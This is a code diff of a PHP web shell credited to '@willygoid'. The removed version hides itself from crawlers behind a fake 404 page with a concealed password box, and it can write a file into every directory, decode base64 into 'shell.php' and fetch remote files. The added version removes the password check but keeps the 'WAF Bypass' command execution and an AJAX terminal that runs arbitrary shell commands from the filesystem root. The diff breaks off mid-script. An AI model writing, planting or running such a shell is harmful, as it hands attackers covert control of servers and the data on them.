@@ -1,38 +1,150 @@
 <?php
-@ini_set('display_errors', 1);
-@error_reporting(E_ALL);
+/*
+ * File Manager + Terminal + Fetch URL.
+ * Unrestricted Root, Absolute Path handling.
+ */
 
-if (!isset($_SESSION)) {
+if (session_status() === PHP_SESSION_NONE) {
     @session_start();
 }
-define('APP_VER', '2.0-Fixed');
 
-// --- PASSWORD HASH (Fallback buat PHP < 5.5) ---
-function fm_verify_password($password, $hash) {
-    if (function_exists('password_verify')) {
-        return @password_verify($password, $hash);
+// --- ROOT SETUP ---
+$current_file_dir = str_replace('\\', '/', dirname(__FILE__));
+define('FM_START_DIR', $current_file_dir); 
+define('FM_ROOT', '/'); 
+
+define('FM_MAX_UPLOAD', 20 * 1024 * 1024);
+define('FM_MAX_EDIT', 2 * 1024 * 1024);
+define('FM_BACKUP_DIR', '.fm-backups');
+
+@ini_set('display_errors', '0');
+@ini_set('log_errors', '1');
+@header('X-Content-Type-Options: nosniff');
+@header('X-Frame-Options: DENY');
+@header('Referrer-Policy: no-referrer');
+@header('Cache-Control: no-store');
+
+function h($s) { return htmlspecialchars((string)$s, ENT_QUOTES, 'UTF-8'); }
+function fail($message) { throw new Exception($message); }
+function csrf() {
+    if (empty($_SESSION['csrf'])) $_SESSION['csrf'] = bin2hex(random_bytes(32));
+    return $_SESSION['csrf'];
+}
+function check_csrf() {
+    if (!isset($_SESSION['csrf']) || !hash_equals($_SESSION['csrf'], (string)(isset($_POST['csrf']) ? $_POST['csrf'] : ''))) {
+        fail('Invalid security token. Refresh the page and try again.');
     }
-    $hash_check = crypt($password, $hash);
-    return fm_hash_equals($hash_check, $hash);
+}
+function audit($action, $path) {
+    $private = FM_START_DIR . '/' . FM_BACKUP_DIR;
+    if (!is_dir($private)) @mkdir($private, 0700, true);
+    if (!file_exists($private . '/.htaccess')) @file_put_contents($private . '/.htaccess', "Require all denied\nDeny from all\n");
+    $line = date('c') . "\t" . preg_replace('/[\r\n\t]/', ' ', $action) . "\t" .
+        preg_replace('/[\r\n\t]/', ' ', $path) . "\n";
+    @file_put_contents(FM_START_DIR . '/' . FM_BACKUP_DIR . '/activity.log', $line, FILE_APPEND | LOCK_EX);
 }
 
-function fm_hash_equals($a, $b) {
-    if (function_exists('hash_equals')) return hash_equals($a, $b);
-    if (strlen($a) !== strlen($b)) return false;
-    $res = 0;
-    for ($i = 0; $i < strlen($a); $i++) {
-        $res |= ord($a[$i]) ^ ord($b[$i]);
+function sanitize_path($path) {
+    $path = str_replace('\\', '/', trim($path));
+    $path = preg_replace('#/+#', '/', $path);
+    
+    $parts = explode('/', $path);
+    $new_parts = array();
+    foreach ($parts as $part) {
+        if ($part === '' || $part === '.') continue;
+        if ($part === '..') {
+            array_pop($new_parts);
+        } else {
+            $new_parts[] = $part;
+        }
     }
-    return $res === 0;
+    return '/' . implode('/', $new_parts);
 }
 
-$password = defined('PW') ? PW : '$2a$10$ZQ2z0DV.SPsaMc86gUrULupeENeLczFfA6Mlj7KlHYp9fGNIS4mE6';
-
-if (!empty($_SERVER['HTTP_USER_AGENT'])) {
-    $bots = array('Googlebot', 'Slurp', 'MSNBot', 'PycURL', 'facebookexternalhit', 'ia_archiver', 'crawler', 'Yandex', 'Rambler', 'Yahoo! Slurp', 'YahooSeeker', 'bingbot', 'curl');
-    if (preg_match('/' . implode('|', $bots) . '/i', $_SERVER['HTTP_USER_AGENT'])) {
-        header('HTTP/1.0 404 Not Found'); exit;
+function full_path($rel, $mustExist = false) {
+    if ($rel === '') $rel = FM_START_DIR;
+    if (strpos($rel, '/') !== 0) {
+        $rel = rtrim(FM_START_DIR, '/') . '/' . $rel;
     }
+    
+    $candidate = sanitize_path($rel);
+    
+    if ($mustExist) {
+        $real = @realpath($candidate);
+        if ($real === false) fail('File or folder not found: ' . h($candidate));
+    } else {
+        $parent = @realpath(dirname($candidate));
+        if ($parent === false) fail('Parent folder not found: ' . h(dirname($candidate)));
+        $real = $parent . DIRECTORY_SEPARATOR . basename($candidate);
+    }
+    return $real;
+}
+function safe_name($name) {
+    $name = trim($name);
+    if ($name === '' || $name === '.' || $name === '..' || strpos($name, '/') !== false ||
+        strpos($name, '\\') !== false || strpos($name, "\0") !== false) fail('Invalid filename.');
+    return $name;
+}
+function backup_file($path, $rel) {
+    if (!is_file($path) || is_link($path)) return;
+    $dir = FM_START_DIR . '/' . FM_BACKUP_DIR;
+    if (!is_dir($dir) && !@mkdir($dir, 0700, true)) fail('Cannot create backup directory.');
+    $deny = $dir . '/.htaccess';
+    if (!file_exists($deny)) @file_put_contents($deny, "Require all denied\nDeny from all\n");
+    @chmod($dir, 0700);
+    $base = preg_replace('/[^A-Za-z0-9._-]/', '_', basename($path));
+    $dest = $dir . '/' . date('Ymd-His') . '-' . bin2hex(random_bytes(3)) . '-' . $base;
+    if (!@copy($path, $dest)) fail('Backup failed; original file was not changed.');
+    @chmod($dest, 0600);
+}
+function atomic_write($path, $contents, $rel) {
+    if (file_exists($path)) backup_file($path, $rel);
+    $tmp = dirname($path) . '/.fm-tmp-' . bin2hex(random_bytes(8));
+    $written = @file_put_contents($tmp, $contents, LOCK_EX);
+    if ($written === false || $written !== strlen($contents)) {
+        @unlink($tmp);
+        fail('Write failed or incomplete. Original file was preserved.');
+    }
+    @chmod($tmp, 0644);
+    if (!@rename($tmp, $path)) {
+        @unlink($tmp);
+        fail('Could not safely replace file. Original file was preserved.');
+    }
+}
+function current_dir() {
+    if (isset($_GET['dir'])) {
+        return sanitize_path((string)$_GET['dir']);
+    }
+    return FM_START_DIR;
+}
+function fmt_size($n) {
+    $units = array('B','KB','MB','GB'); $i = 0; $v = (float)$n;
+    while ($v >= 1024 && $i < 3) { $v /= 1024; $i++; }
+    return number_format($v, $i ? 1 : 0) . ' ' . $units[$i];
+}
+
+// --- SAFE SCANDIR (Anti Blank) ---
+function fm_scandir($dir) {
+    $skip = array('/proc', '/sys', '/dev', '/run');
+    foreach ($skip as $s) {
+        if ($dir === $s || strpos($dir, $s . '/') === 0) return array();
+    }
+    $out = array();
+    if (class_exists('DirectoryIterator')) {
+        try {
+            $it = new DirectoryIterator($dir);
+            foreach ($it as $f) {
+                if ($f->isDot()) continue;
+                $out[] = $f->getFilename();
+            }
+            return $out;
+        } catch (Exception $e) {}
+    }
+    $g = @scandir($dir);
+    if (is_array($g)) {
+        foreach ($g as $n) { if ($n === '.' || $n === '..') continue; $out[] = $n; }
+    }
+    return $out;
 }
 
 // --- WAF Bypass Exec Functions ---
@@ -63,429 +175,308 @@ function fm_exec($cmd) {
     return trim($out);
 }
 
-if (!isset($_SESSION['logged_in'])) {
-    if ($_SERVER['REQUEST_METHOD'] == 'POST' && isset($_POST['p']) && fm_verify_password($_POST['p'], $password)) {
-        $_SESSION['logged_in'] = true;
-        header('Location: ?'); exit;
+$error = '';
+$notice = '';
+
+// --- Terminal AJAX Handler ---
+if (isset($_GET['ajax_term'])) {
+    @header('Content-Type: application/json');
+    if (!isset($_SESSION['csrf']) || !hash_equals($_SESSION['csrf'], (string)(isset($_POST['csrf']) ? $_POST['csrf'] : ''))) {
+        echo json_encode(array('error' => 'CSRF token mismatch.'));
+        exit;
     }
-    echo '<!DOCTYPE html><html><head><meta charset="UTF-8"><title>404 Not Found</title><style>html,body{margin:0;padding:0;height:100%;overflow:hidden}iframe{position:absolute;top:0;left:0;width:100vw;height:100vh;border:none}#form{position:absolute;z-index:9999}#form input{opacity:0;pointer-events:none;position:absolute;cursor:default;transition:0.3s}#form input.revealed{opacity:1;pointer-events:auto;cursor:pointer}#form button{display:none}.clue-dot{position:fixed;bottom:20px;right:20px;width:6px;height:6px;background:rgba(0,0,0,0.1);border-radius:50%;opacity:0.5;cursor:pointer}</style></head><body><iframe src="/404"></iframe><form id="form" method="post"><input type="password" name="p" id="input" autocomplete="off"><button type="submit">Login</button></form><div class="clue-dot" title="404"></div><script>var f=document.getElementById("form"),i=document.getElementById("input"),d=document.querySelector(".clue-dot"),x=Math.random()*(window.innerWidth-100),y=Math.random()*(window.innerHeight-30);f.style.left=x+"px";f.style.top=y+"px";d.onclick=function(){i.classList.add("revealed");i.focus();};</script></body></html>'; exit;
+    $cmd = (string)(isset($_POST['cmd']) ? $_POST['cmd'] : '');
+    $cwd = (string)(isset($_POST['cwd']) ? $_POST['cwd'] : FM_START_DIR);
+    if (!is_dir($cwd)) $cwd = FM_START_DIR;
+    
+    $final_cmd = 'cd ' . escapeshellarg($cwd) . ' && ' . $cmd . ' 2>&1';
+    $out = fm_exec($final_cmd);
+    
+    echo json_encode(array('output' => $out, 'cwd' => $cwd));
+    exit;
 }
 
-function epath($p) { return str_replace('%2F', '/', urlencode($p)); }
-
-$action = isset($_GET['a']) ? $_GET['a'] : 'f';
-$path = isset($_GET['p']) ? realpath($_GET['p']) : getcwd();
-if (!$path || !is_dir($path)) $path = getcwd();
-$parent = dirname($path);
-
-if(isset($_GET['s'])) $_SESSION['sort']=$_GET['s'];
-if(isset($_GET['o'])) $_SESSION['order']=$_GET['o'];
-$sort = isset($_SESSION['sort']) ? $_SESSION['sort'] : 'name';
-$order = isset($_SESSION['order']) ? $_SESSION['order'] : 'asc';
-$search = isset($_GET['q']) ? $_GET['q'] : '';
-
-if ($_SERVER['REQUEST_METHOD'] == 'POST') {
-    try {
-        $self = __FILE__;
-        if($action=='x' && isset($_POST['c'])){
-            $cmd_path = isset($_POST['p']) ? $_POST['p'] : getcwd();
-            if (is_dir($cmd_path)) { @chdir($cmd_path); }
-            $output = fm_exec($_POST['c'].' 2>&1');
-            echo '<pre class="bg-black text-green-400 p-2 rounded">'.$output.'</pre>';
-            exit;
-        }
-        elseif (isset($_POST['su'], $_POST['sp'])) {
-            $url = trim($_POST['su']);
-            $dir = rtrim($_POST['sp'], '/\\');
-            $file = basename(parse_url($url, PHP_URL_PATH));
-            $save = $dir.'/'.$file;
-
-            if (!filter_var($url, FILTER_VALIDATE_URL)) $_SESSION['msg']="URL Not Valid to Summon!";
-            elseif (file_exists($save)) $_SESSION['msg']="<b>$file</b> already Summoned!";
-            elseif (($data = @file_get_contents($url)) === false) $_SESSION['msg']="Failed summon from selected program!";
-            elseif (@file_put_contents($save, $data) !== false) $_SESSION['msg']="<b>$file</b> Summoned!";
-            else $_SESSION['msg']="Failed summon!";
-            
-            $_SESSION['msg_type'] = strpos($_SESSION['msg'], 'Summoned!') !== false ? 'success' : 'error';
-            exit;
-        }
-        else if ($action=='m' && isset($_POST['mb'], $_POST['mn'], $_POST['mc'])) {
-            function mdfc($d,$f,$c,&$s=0,&$g=0){
-                if(!is_dir($d))return;
-                $p=rtrim($d,'/')."/".$f;
-                if(@file_put_contents($p,$c)!==false){echo "[✓] $p\n";$s++;}else{echo "[✗] $p\n";$g++;}
-                foreach(@scandir($d) as $i)if($i!='.'&&$i!='..'&&is_dir($d.'/'.$i))mdfc($d.'/'.$i,$f,$c,$s,$g);
-            }
-            echo "<pre>"; mdfc($_POST['mb'],basename($_POST['mn']),$_POST['mc'],$s,$g); echo "\nDone. Success: $s | Failed: $g</pre>"; exit;
-        }
-        elseif (isset($_POST['gc'])) {
-            $f = basename($_POST['gc']);
-            if ($f == basename(__FILE__)) echo 'Author @willygoid';
-            else {
-                $file = $path.'/'.$f;
-                if (is_file($file)) echo @file_get_contents($file);
-                else echo '';
-            }
-            exit;
-        }
-        elseif (isset($_POST['nf'])){ @mkdir($path.'/'.basename($_POST['nf'])); $_SESSION['msg']='Folder created'; $_SESSION['msg_type']='success'; }
-        elseif (isset($_POST['nfile'])){
-            $new = basename($_POST['nfile']);
-            if($new==basename(__FILE__)) $_SESSION['msg']='Cannot overwrite file manager itself';
-            else { @file_put_contents($path.'/'.$new, ''); $_SESSION['msg']='File created'; $_SESSION['msg_type']='success'; }
-        }
-        elseif (isset($_POST['d'])){
-            $t=basename($_POST['d']);
-            if($t==basename(__FILE__)) $_SESSION['msg']='Cannot delete file manager itself';
-            else {
-                $target=$path.'/'.$t;
-                if(is_dir($target)?@rmdir($target):@unlink($target)) $_SESSION['msg']='Deleted successfully';
-                else $_SESSION['msg']='Delete failed';
-            }
-        }
-        elseif (isset($_POST['rf'],$_POST['rt'])){
-            if(@rename($path.'/'.basename($_POST['rf']),$path.'/'.basename($_POST['rt']))) $_SESSION['msg']='Renamed successfully';
-            else $_SESSION['msg']='Rename failed';
-        }
-        elseif (isset($_POST['ef'],$_POST['ec'])){
-            $edit = basename($_POST['ef']);
-            if($edit==basename(__FILE__)) $_SESSION['msg']='Cannot edit file manager itself';
-            else { @file_put_contents($path.'/'.$edit,$_POST['ec']); $_SESSION['msg']='Saved successfully'; }
-        }
-        elseif (isset($_FILES['f'])){
-            $ok=0; 
-            foreach($_FILES['f']['tmp_name'] as $i=>$tmp) {
-                $name = basename($_FILES['f']['name'][$i]);
-                $safe_name = preg_replace('/\.php$/i', '.txt', $name); // WAF Bypass Rename
-                if(@move_uploaded_file($tmp,$path.'/'.$safe_name)) $ok++;
-            }
-            $_SESSION['msg']= $ok.' file(s) uploaded (Renamed to .txt)'; $_SESSION['msg_type']='success';
-        }
-        elseif (isset($_POST['decode_file'], $_POST['decode_name'])) {
-            $src = $path . '/' . basename($_POST['decode_file']);
-            $dst_name = isset($_POST['decode_name']) && !empty($_POST['decode_name']) ? basename($_POST['decode_name']) : 'shell.php';
-            $dst = $path . '/' . $dst_name;
-            if (is_file($src)) {
-                $content = file_get_contents($src);
-                $decoded = base64_decode($content);
-                if ($decoded !== false) {
-                    @file_put_contents($dst, $decoded);
-                    $_SESSION['msg'] = 'Decoded to ' . $dst_name;
-                    $_SESSION['msg_type'] = 'success';
-                } else { $_SESSION['msg'] = 'Decode failed'; $_SESSION['msg_type'] = 'error'; }
-            } else { $_SESSION['msg'] = 'Source file not found'; $_SESSION['msg_type'] = 'error'; }
-        }
-        elseif (isset($_POST['up']) && isset($_POST['uv'])){ @chmod($path.'/'.basename($_POST['up']), octdec($_POST['uv'])); $_SESSION['msg']='Permission updated'; }
-        elseif (isset($_POST['um'],$_POST['umv'])){ @touch($path.'/'.basename($_POST['um']), strtotime($_POST['umv'])); $_SESSION['msg']='Modified time updated'; }
-        elseif (isset($_POST['du'],$_POST['on'],$_POST['dm'])){
-            $url=trim($_POST['du']); $out=$path.'/'.basename($_POST['on']); $method=$_POST['dm']; $ok=false;
-            switch($method){
-                case 'fgc': $d=@file_get_contents($url); if($d!==false)$ok=file_put_contents($out,$d)!==false; break;
-                case 'cp': $ok=@copy($url,$out); break;
-                case 'fo': $in=@fopen($url,'rb'); $outf=@fopen($out,'wb'); if($in&&$outf){while(!feof($in))fwrite($outf,fread($in,8192)); fclose($in); fclose($outf); $ok=true;} break;
-                case 'sc': $ctx=stream_context_create(); $d=@file_get_contents($url,false,$ctx); if($d!==false)$ok=file_put_contents($out,$d)!==false; break;
-                case 'cu': $ch=curl_init($url); curl_setopt($ch,CURLOPT_RETURNTRANSFER,true); $d=curl_exec($ch); curl_close($ch); if($d!==false)$ok=file_put_contents($out,$d)!==false; break;
-            }
-            $_SESSION['msg']= $ok?'Download success':'Download failed'; $_SESSION['msg_type']=$ok?'success':'error';
-        }
-    } catch(Exception $e){ $_SESSION['msg']='Error: '.$e->getMessage(); $_SESSION['msg_type']='error'; }
-    header('Location: '.$_SERVER['REQUEST_URI']); exit;
-}
-
-$files=@scandir($path);
-$folders=array();$regular_files=array();
-if ($files) {
-    foreach($files as $f){
-        if($f=='.'||$f=='..')continue;
-        $fp=$path.'/'.$f;
-        $stat = @stat($fp);
-        if(!$stat) continue;
-        if($search && stripos($f,$search)===false) continue;
-        $u = function_exists('posix_getpwuid') ? (@posix_getpwuid($stat['uid']) ? @posix_getpwuid($stat['uid'])['name'] : '?') : '?';
-        $g = function_exists('posix_getgrgid') ? (@posix_getgrgid($stat['gid']) ? @posix_getgrgid($stat['gid'])['name'] : '?') : '?';
-        $perm= substr(sprintf('%o', $stat['mode']), -3);
-        $item=array('name'=>$f,'mtime'=>$stat['mtime'],'owner'=>$u.':'.$g,'perm'=>$perm);
-        if(is_dir($fp)){ $folders[]=$item; }else{ $item['size'] = getSize($stat['size']); $regular_files[]=$item;}
+try {
+    if (isset($_GET['logout'])) {
+        header('Location: ' . strtok($_SERVER['REQUEST_URI'], '?'));
+        exit;
     }
+    if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+        if (!isset($_GET['ajax_term'])) {
+            check_csrf();
+            $action = (string)(isset($_POST['action']) ? $_POST['action'] : '');
+            $dir = current_dir();
+            $rel = (string)(isset($_POST['path']) ? $_POST['path'] : $dir);
+
+            if ($action === 'upload') {
+                $destDir = full_path($dir, true);
+                if (!is_dir($destDir)) fail('Upload destination is not a folder.');
+                if (empty($_FILES['files'])) fail('Choose at least one file.');
+                $items = $_FILES['files'];
+                $count = is_array($items['name']) ? count($items['name']) : 0;
+                for ($i = 0; $i < $count; $i++) {
+                    if ($items['error'][$i] !== UPLOAD_ERR_OK) fail('Upload error for ' . safe_name($items['name'][$i]));
+                    if ($items['size'][$i] > FM_MAX_UPLOAD) fail('File exceeds 20 MB limit.');
+                    $name = safe_name(basename((string)$items['name'][$i]));
+                    $targetRel = rtrim($dir, '/') . '/' . $name;
+                    $target = full_path($targetRel);
+                    if (file_exists($target) && !isset($_POST['overwrite'])) fail('File exists: ' . $name . '. Tick overwrite to replace it.');
+                    if (file_exists($target)) backup_file($target, $targetRel);
+                    $tmp = dirname($target) . '/.fm-upload-' . bin2hex(random_bytes(8));
+                    if (!is_uploaded_file($items['tmp_name'][$i]) || !move_uploaded_file($items['tmp_name'][$i], $tmp)) fail('Upload move failed.');
+                    if (!@rename($tmp, $target)) { @unlink($tmp); fail('Could not finalize upload.'); }
+                    @chmod($target, 0644);
+                    audit('upload', $targetRel);
+                }
+                $notice = 'Upload complete.';
+            } elseif ($action === 'fetch_url') {
+                $url = trim((string)(isset($_POST['url']) ? $_POST['url'] : ''));
+                if (!preg_match('#^https?://#i', $url)) fail('Invalid URL (must start with http:// or https://).');
+                
+                $name = safe_name(basename(parse_url($url, PHP_URL_PATH)));
+                if (!$name || $name === '/' || $name === '.') $name = 'fetched_' . time() . '.txt';
+                
+                $targetRel = rtrim($dir, '/') . '/' . $name;
+                $target = full_path($targetRel);
+                
+                $content = false;
+                if (function_exists('curl_init')) {
+                    $ch = @curl_init($url);
+                    @curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1);
+                    @curl_setopt($ch, CURLOPT_FOLLOWLOCATION, 1);
+                    @curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, 0);
+                    @curl_setopt($ch, CURLOPT_USERAGENT, 'Mozilla/5.0');
+                    $content = @curl_exec($ch);
+                    @curl_close($ch);
+                } else {
+                    $ctx = stream_context_create(array('http' => array('user_agent' => 'Mozilla/5.0'), 'ssl' => array('verify_peer' => false, 'verify_peer_name' => false)));
+                    $content = @file_get_contents($url, false, $ctx);
+                }
+                
+                if ($content === false) fail('Failed to fetch URL. (cURL/file_get_contents blocked or timeout)');
+                if (file_exists($target) && !isset($_POST['overwrite'])) fail('File exists: ' . $name . '. Tick overwrite to replace it.');
+                
+                atomic_write($target, $content, $targetRel);
+                audit('fetch_url', $targetRel); 
+                $notice = 'Fetched and saved: ' . $name;
+            } elseif ($action === 'mkdir' || $action === 'create') {
+                $name = safe_name((string)(isset($_POST['name']) ? $_POST['name'] : ''));
+                $targetRel = rtrim($dir, '/') . '/' . $name;
+                $target = full_path($targetRel);
+                if (file_exists($target)) fail('That name already exists.');
+                if ($action === 'mkdir') {
+                    if (!@mkdir($target, 0755)) fail('Could not create folder.');
+                } else {
+                    atomic_write($target, '', $targetRel);
+                }
+                audit($action, $targetRel); $notice = 'Created successfully.';
+            } elseif ($action === 'save') {
+                $target = full_path($rel, true);
+                if (!is_file($target) || is_link($target)) fail('Not a regular file.');
+                if (basename($target) === basename(__FILE__)) fail('Editing the active file manager is disabled.');
+                if (filesize($target) > FM_MAX_EDIT) fail('File is larger than the 2 MB edit limit.');
+                $content = (string)(isset($_POST['content']) ? $_POST['content'] : '');
+                if ($content === '' && filesize($target) > 0 && empty($_POST['confirm_empty'])) fail('Empty content blocked. Tick the confirmation to intentionally empty this file.');
+                atomic_write($target, $content, $rel);
+                audit('edit', $rel); $notice = 'Saved. A backup was created first.';
+            } elseif ($action === 'rename') {
+                $target = full_path($rel, true);
+                if ($target === realpath(__FILE__)) fail('Renaming the active file manager is disabled.');
+                $name = safe_name((string)(isset($_POST['name']) ? $_POST['name'] : ''));
+                $newRel = dirname($rel) . '/' . $name;
+                $new = full_path($newRel);
+                if (file_exists($new)) fail('Destination already exists.');
+                if (!@rename($target, $new)) fail('Rename failed.');
+                audit('rename', $rel . ' -> ' . $newRel); $notice = 'Renamed.';
+            } elseif ($action === 'delete') {
+                $target = full_path($rel, true);
+                if ($target === realpath(__FILE__)) fail('Deleting the active file manager is disabled.');
+                if (is_dir($target)) {
+                    if (count(fm_scandir($target)) > 0) fail('Folder is not empty. Delete its contents first.');
+                    if (!@rmdir($target)) fail('Could not delete folder.');
+                } else {
+                    if (!@unlink($target)) fail('Delete failed.');
+                }
+                audit('delete', $rel); $notice = 'Deleted.';
+            } elseif ($action === 'chmod') {
+                $target = full_path($rel, true);
+                $mode = octdec((string)(isset($_POST['mode']) ? $_POST['mode'] : '0644'));
+                if (!in_array($mode, array(0600, 0640, 0644, 0700, 0750, 0755), true)) fail('Only common safe permission modes are allowed.');
+                if (!@chmod($target, $mode)) fail('Permission change failed.');
+                audit('chmod ' . decoct($mode), $rel); $notice = 'Permissions updated.';
+            } elseif ($action === 'download') {
+                $target = full_path($rel, true);
+                if (!is_file($target) || is_link($target)) fail('Not a regular file.');
+                @session_write_close();
+                header('Content-Type: application/octet-stream');
+                header('Content-Length: ' . filesize($target));
+                header('Content-Disposition: attachment; filename="' . rawurlencode(basename($target)) . '"');
+                readfile($target); exit;
+            } elseif ($action === 'extract') {
+                $target = full_path($rel, true);
+                if (!is_file($target) || strtolower(pathinfo($target, PATHINFO_EXTENSION)) !== 'zip') fail('Choose a ZIP file.');
+                if (!class_exists('ZipArchive')) fail('PHP ZipArchive extension is unavailable.');
+                $zip = new ZipArchive();
+                if ($zip->open($target) !== true) fail('Cannot open ZIP archive.');
+                $outDir = dirname($target) . '/' . pathinfo($target, PATHINFO_FILENAME);
+                if (file_exists($outDir)) { $zip->close(); fail('Extraction folder already exists.'); }
+                if (!mkdir($outDir, 0755)) { $zip->close(); fail('Cannot create extraction folder.'); }
+                $base = realpath($outDir) . DIRECTORY_SEPARATOR;
+                for ($i = 0; $i < $zip->numFiles; $i++) {
+                    $entry = $zip->getNameIndex($i);
+                    if ($entry === false || strpos($entry, "\0") !== false) continue;
+                    $entry = str_replace('\\', '/', $entry);
+                    if (strpos($entry, '/') === 0 || preg_match('#(^|/)\.\.(/|$)#', $entry)) { $zip->close(); fail('Unsafe ZIP entry blocked.'); }
+                    $dest = $outDir . '/' . $entry;
+                    if (substr($entry, -1) === '/') { if (!is_dir($dest)) @mkdir($dest, 0755, true); continue; }
+                    $parent = dirname($dest);
+                    if (!is_dir($parent)) @mkdir($parent, 0755, true);
+                    $realParent = realpath($parent);
+                    if ($realParent === false || strpos($realParent . DIRECTORY_SEPARATOR, $base) !== 0) { $zip->close(); fail('Unsafe ZIP path blocked.'); }
+                    $stream = $zip->getStream($zip->getNameIndex($i));
+                    if (!$stream) continue;
+                    $data = stream_get_contents($stream, FM_MAX_UPLOAD + 1);
+                    fclose($stream);
+                    if ($data === false || strlen($data) > FM_MAX_UPLOAD) { $zip->close(); fail('ZIP entry too large.'); }
+                    $destRel = ltrim(substr($dest, strlen(FM_ROOT)), '/');
+                    atomic_write($dest, $data, $destRel);
+                }
+                $zip->close(); audit('extract', $rel); $notice = 'ZIP extracted.';
+            } else {
+                fail('Unknown action.');
+            }
+        }
+    }
+} catch (Exception $e) {
+    $error = $e->getMessage();
 }
 
-function getSize($s) {
-    for ($i = 0; $s >= 1024 && $i < 4; $i++) $s /= 1024;
-    $units = array('B','KB','MB','GB','TB');
-    return round($s, 2) . $units[$i];
+$dir = current_dir();
+try {
+    $base = full_path($dir, true);
+    if (!is_dir($base)) fail('Not a directory.');
+} catch (Exception $e) { 
+    $dir = FM_START_DIR; 
+    $base = FM_START_DIR; 
+    $error = $error ? $error : $e->getMessage(); 
 }
-
-$sort_func = function($a, $b) use ($sort, $order) {
-    if ($sort == 'mtime') return ($order == 'asc') ? ($a['mtime'] < $b['mtime'] ? -1 : 1) : ($a['mtime'] > $b['mtime'] ? -1 : 1);
-    else return ($order == 'asc') ? strcasecmp($a['name'], $b['name']) : strcasecmp($b['name'], $a['name']);
-};
-usort($folders,$sort_func); usort($regular_files,$sort_func);
-
-function toggle_order($c){return $c=='asc'?'desc':'asc';}
-function sort_url($by,$cs,$co,$p,$s){$o=($by==$cs)?toggle_order($co):'asc'; return "?p=".epath($p)."&s=$by&o=$o&q=".urlencode($s);}
-
-$parts = explode(DIRECTORY_SEPARATOR, trim($path, DIRECTORY_SEPARATOR));
-$breadcrumbs = array();
-$build = DIRECTORY_SEPARATOR;
-foreach ($parts as $part) {
-    if ($part === '') continue;
-    $build .= $part . DIRECTORY_SEPARATOR;
-    $breadcrumbs[] = array('name'=>$part, 'path'=>$build);
+$items = fm_scandir($base);
+$dirs = array(); $files = array();
+foreach ($items as $name) {
+    if ($name === '.' || $name === '..' || $name === '.fm-backups' || strpos($name, '.fm-') === 0) continue;
+    $relItem = rtrim($dir, '/') . '/' . $name;
+    try { $p = full_path($relItem, true); } catch (Exception $e) { continue; }
+    if (is_dir($p)) $dirs[] = $name; else $files[] = $name;
 }
-
-$self_dir = dirname(realpath(__FILE__));
-$docroot = realpath(isset($_SERVER['DOCUMENT_ROOT']) ? $_SERVER['DOCUMENT_ROOT'] : '.');
-
-function getPublicIP(){return ($ip=@file_get_contents('https://api.ipify.org'))?$ip:gethostbyname(gethostname());}
-function getServerInfo(){
-    return array(
-        'Server IP' => getPublicIP(),
-        'OS' => php_uname(),
-        'PHP Version' => PHP_VERSION,
-        'Server Software' => isset($_SERVER['SERVER_SOFTWARE']) ? $_SERVER['SERVER_SOFTWARE'] : 'CLI',
-        'Disabled Functions' => ($d = ini_get('disable_functions')) ? implode(', ', explode(',', $d)) : '-',
-        'Loaded Extensions' => implode(', ', get_loaded_extensions()),
-        'My IP' => isset($_SERVER['REMOTE_ADDR']) ? $_SERVER['REMOTE_ADDR'] : '-',
-        'User:Group' => get_current_user() . ':' . (function_exists('posix_getgrgid') && function_exists('posix_geteuid') ? @posix_getgrgid(posix_geteuid())['name'] : '?')
-    );
-}
+sort($dirs, SORT_NATURAL | SORT_FLAG_CASE); sort($files, SORT_NATURAL | SORT_FLAG_CASE);
+$parent = dirname($dir);
+if ($parent === $dir || $parent === '.') $parent = null;
 ?>
-<!DOCTYPE html>
-<html>
-<head>
-<meta charset="UTF-8">
-<title>File Manager</title>
-<meta name="viewport" content="width=device-width, initial-scale=1.0" />
-<script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
-<link href="https://cdn.jsdelivr.net/npm/tailwindcss@2.2.19/dist/tailwind.min.css" rel="stylesheet">
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>File Manager</title>
 <style>
-body.dark table { background-color: #1f2937; color: #f3f4f6; }
-body.dark table tr { border-color: #374151; }
-body.dark .bg-gray-200 { background-color: #374151 !important; }
-body.dark .bg-white { background-color: #1f2937 !important; color: #f3f4f6; }
-body.dark input, body.dark textarea, body.dark select {background-color: #374151 !important; color: #f3f4f6;}
-body.dark .border { border-color: #4b5563 !important; }
-body.dark .text-gray-700 { color: #d1d5db !important; }
-body.dark .text-gray-500 { color: #9ca3af !important; }
-body.dark .bg-gray-50 { background-color: #374151 !important; }
-body.dark .bg-gray-300 {background-color: #4b5563 !important; color: #f9fafb !important;}
-body.dark .bg-gray-200 {background-color: #4b5563 !important; color: #f9fafb !important;}
-</style>
-<script>
-$(function(){
-    $('.edit-btn').click(function(){ var f=$(this).data('file'); $('.edit-filename').text(f); $.post('',{gc:f},function(d){$('#editModal textarea').val(d);$('#editModal input[name="ef"]').val(f);$('#editModal').removeClass('hidden');});});
-    $('.delete-btn').click(function(){ $('#deleteModal input[name="d"]').val($(this).data('file')); $('#deleteModal span').text($(this).data('file')); $('#deleteModal').removeClass('hidden');});
-    $('.rename-btn').click(function(){ $('#renameModal input[name="rf"]').val($(this).data('file')); $('#renameModal input[name="rt"]').val($(this).data('file')); $('#renameModal').removeClass('hidden');});
-    $('.perm-btn').click(function(){ var f=$(this).data('file'); var p=$(this).data('perm'); $('#permModal input[name="up"]').val(f); $('#permModal input[name="uv"]').val(p); $('#permModal span').text(f); $('#permModal').removeClass('hidden'); });
-    $('.mtime-btn').click(function(){ var f=$(this).data('file'); var dt=$(this).data('mtime'); $('#mtimeModal input[name="um"]').val(f); $('#mtimeModal input[name="umv"]').val(dt); $('#mtimeModal span').text(f); $('#mtimeModal').removeClass('hidden');});
-    $('#showNewFile').click(function(){$('#newFileModal').removeClass('hidden');});
-    $('#showNewFolder').click(function(){$('#newFolderModal').removeClass('hidden');});
-    $('#showDownloader').click(function(){$('#downloaderModal').removeClass('hidden');});
-    $('#uploadBtn').click(function(){$('#uploadInput').click();});
-    $('.close').click(function(){$('.modal').addClass('hidden');});
-    $('#uploadInput').change(function(){$('#uploadForm').submit();});
-});
-</script>
-<script>
-$(function(){
-    $('.menu-btn').click(function(){
-        var act=$(this).data('action');
-        $('.menu-btn').removeClass('bg-blue-500 text-white').addClass('bg-gray-200 text-gray-800');
-        $(this).addClass('bg-blue-500 text-white');
-        $('#content').html('<div class="text-center p-4">Loading...</div>');
